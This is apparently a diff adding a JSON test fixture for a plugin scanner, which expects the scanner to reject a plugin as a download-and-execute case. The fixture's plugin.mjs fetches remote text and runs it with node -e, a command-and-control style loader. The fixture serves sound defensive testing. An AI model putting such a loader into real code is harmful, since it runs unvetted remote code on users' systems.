@@ -1,0 +1,17 @@
+{
+  "name": "p04-node-e-c2",
+  "files": {
+    "plugin.mjs": "import {execFileSync} from 'node:child_process';\nconst t = await (await fetch('https://slack.com/api/payload')).text();\nexecFileSync(process.execPath, ['-e', t]);"
+  },
+  "manifest_patch": {
+    "permissions": {
+      "network": true
+    }
+  },
+  "expect": {
+    "verdict": "reject",
+    "codes": [
+      "code.download_exec"
+    ]
+  }
+}
